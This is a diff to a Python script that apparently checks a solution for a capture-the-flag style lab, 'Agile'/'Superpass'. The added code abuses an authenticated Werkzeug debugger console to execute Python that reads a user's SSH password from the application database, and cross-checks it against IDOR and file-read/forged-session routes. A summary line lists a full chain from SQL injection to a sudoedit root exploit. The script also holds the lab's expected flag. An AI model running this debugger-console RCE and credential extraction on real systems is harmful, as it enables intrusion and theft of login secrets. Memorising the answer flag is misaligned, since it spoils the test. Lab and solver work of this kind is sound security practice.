@@ -350,6 +350,37 @@ def main():
     )
 
 
+    # Complete Agile's intended post-RCE route: use the live application's
+    # database connection from the authenticated Werkzeug console and recover
+    # corum's SSH credential from the real passwords table.
+    db_query = (
+        "SELECT password FROM passwords "
+        "WHERE user_id=2 AND username='corum' AND url='Agile SSH'"
+    )
+    db_command = (
+        "print('CORUM_DB_SECRET=' + "
+        "(lambda conn: (lambda cursor: "
+        "(cursor.execute(" + repr(db_query) + "), cursor.fetchone()['password'])[1]"
+        ")(conn.cursor()))(__import__('app').connect()))"
+    )
+    db_result = session.get(
+        http_root + "/console",
+        headers=superpass_headers,
+        params={
+            "__debugger__": "yes",
+            "cmd": db_command,
+            "frm": "0",
+            "s": debugger_secret,
+        },
+        timeout=12,
+    )
+    db_password_match = re.search(r"CORUM_DB_SECRET=([0-9a-f]{20})", db_result.text)
+    assert db_result.status_code == 200 and db_password_match, (
+        "Werkzeug RCE could not query the Superpass database for corum's SSH credential: "
+        f"{db_result.text[:1500]}"
+    )
+    db_corum_password = db_password_match.group(1)
+
     secret_match = re.search(r'SECRET_KEY\s*=\s*"([^"]+)"', lfi.text)
     assert secret_match, "Superpass application source did not disclose its configured session key"
     secret = secret_match.group(1)
@@ -368,11 +399,14 @@ def main():
     )
     assert corum_match, "The forged Superpass session did not expose the expected SSH vault entry"
     session_corum_password = corum_match.group(1)
-    # Use the credential obtained through IDOR for the actual SSH login.
-    # The independent static-session path and Werkzeug RCE are verified separately.
+    # Keep all three original Agile/release-day paths independently grounded:
+    # database extraction is the intended route; IDOR and static-session forgery
+    # remain additional release-day paths to the same credential.
     idor_corum_password = idor_corum_match.group(1)
-    assert idor_corum_password == session_corum_password, "The IDOR and file-read/session paths disagree on the SSH credential"
-    corum_password = idor_corum_password
+    assert db_corum_password == idor_corum_password == session_corum_password, (
+        "The debugger/database, IDOR and file-read/session paths disagree on the SSH credential"
+    )
+    corum_password = db_corum_password
     web_flag = WEB_FLAG_RE.search(vault.text)
     assert web_flag and web_flag.group(0) == "TTP{q7m2v5k4r3x6p2wy}", "Superpass vault did not expose the expected Web Flag"
 
@@ -498,7 +532,7 @@ for candidate in sys.argv[1:]:
 
     print(
         "PASS: QReader WebSocket SQLi -> QA credential reuse -> Superpass Werkzeug PIN/console RCE, IDOR and LFI/session "
-        "alternate paths -> IDOR-derived corum SSH -> internal Chrome Debug -> SSH edwards -> sudoedit CVE -> Root."
+        "alternate paths -> debugger-to-database-derived corum SSH (IDOR and static-session alternatives verified) -> internal Chrome Debug -> SSH edwards -> sudoedit CVE -> Root."
     )
 
 
